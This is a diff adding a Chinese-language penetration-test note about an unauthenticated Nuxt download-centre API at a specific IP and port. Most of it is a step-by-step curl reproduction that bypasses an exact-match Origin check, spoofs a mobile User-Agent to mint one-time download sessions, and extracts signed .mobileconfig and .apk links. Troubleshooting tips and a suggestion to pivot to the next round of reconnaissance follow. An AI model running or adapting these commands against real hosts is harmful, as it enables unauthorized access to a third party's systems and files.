@@ -1,0 +1,71 @@
+# Nuxt 下载中心未授权 API + Origin 精确匹配门禁绕过
+
+## 结论
+
+下载中心的页面不是静态压缩包，而是一串 API：
+
+| 接口 | 鉴权 | 说明 |
+|---|---|---|
+| GET /api/lines | 无 | 返回 androidEnabled / iosEnabled / warning |
+| POST /api/download/ios-redirect | Origin 门禁 | 下发签名安装 URL |
+| POST /api/download/prepare | Origin 门禁 + 移动 UA | 下发一次性 redirectPath 与 download-session |
+| GET /api/download/{hash} | 需 download-session | 302 到 OSS 上的 .mobileconfig / .apk |
+
+门禁实现是「Origin 头必须精确等于 `https://<host>:<port>`」，不是域名后缀匹配，也不校验 Referer/签名。加一行 Origin 即完全绕过。一次性会话 60 秒过期，但可无限重签。
+
+## 完整复现
+
+```bash
+H=https://38.190.211.170:32028
+O='Origin: https://38.190.211.170:32028'
+
+# 0. 线路状态（无凭据即可）
+curl -sk --noproxy '*' $H/api/lines
+# → 200 {"androidEnabled":true,"iosEnabled":true,"warning":null}
+
+# 1. 阴性对照：不带 Origin
+curl -sk --noproxy '*' -X POST $H/api/download/ios-redirect \
+  -H 'Content-Type: application/json' -d '{}'
+# → 403 {"statusCode":403,"statusMessage":"Invalid request origin"}
+
+# 2. 绕过：补 Origin
+curl -sk --noproxy '*' -X POST $H/api/download/ios-redirect \
+  -H "$O" -H 'Content-Type: application/json' -d '{}'
+# → 200 {"code":0,"msg":"success","url":"https://<oss>/a0001?params1=..&params2=.."}
+
+# 3. 服务端下发一次性下载会话（prepare 额外校验移动 UA）
+curl -sk --noproxy '*' -c ck.txt -X POST $H/api/download/prepare \
+  -H "$O" \
+  -H 'User-Agent: Mozilla/5.0 (Linux; Android 13) Mobile' \
+  -H 'Content-Type: application/json' \
+  -d '{"selection":{"kind":"speed"},"device":{"platform":"Linux armv8l","maxTouchPoints":5}}'
+# → 200 {"redirectPath":"/api/download/5ca33ff0...","expiresIn":60}
+#   Set-Cookie: download-session=<opaque>
+
+# 4. 兑换（-i 看 Location，别跟随）
+curl -sk --noproxy '*' -b ck.txt -i $H/api/download/5ca33ff0... | grep -i '^location'
+# → 302 Location: https://<oss>/test/<slug>_signed.mobileconfig
+
+# 5. 安卓分支：把 selection.kind 换成 android，其余同 3/4
+# → 302 Location: https://<oss>/c7/app/<name>.apk
+```
+
+## 判据
+
+- 同一请求 无 Origin=403 / 有 Origin=200，且 200 的 body 是业务 JSON 而不是错误页 → 门禁绕过成立。
+- prepare 返回 `redirectPath` + `expiresIn` + `Set-Cookie download-session` → 会话签发成功。
+- 兑换返回 302 且 Location 是外部 OSS 上的 .mobileconfig/.apk → 未授权读取成立。
+- mobileconfig 是 plist，取 `<key>URL</key><string>` 即 Web Clip 落地域名（下载链路的上游入口，可作为下一轮侦察起点）。
+
+## 失败时常见原因
+
+- Origin 风格不对：写成 `http://`、带尾斜杠、写成域名而非实际 IP:端口，都会维持 403。
+- 用 JSON 但 Content-Type 缺失/写成 form → 400 或被门禁先拦。
+- prepare 不带移动 UA（或带了桌面 UA）→ 不判为移动端，403/400。
+- redirectPath 过期（60s）或换会话（Cookie 不同）→ 404/403，重走 prepare。
+- 目标在 CDN 后且要求 TLS SNI 与 Host 一致时，直接 IP 访问需 `--resolve`/`--connect-to`。
+
+## 证伪条件
+
+- 若不带 Origin、不带 Cookie 时 prepare/ios-redirect 仍返 200，则「Origin 门禁」子结论不成立（只是无鉴权的公开接口）。
+- 若返回的 url/Location 打不开（OSS 桶权限收紧），则「泄露可用」不成立，降级为纯信息面。
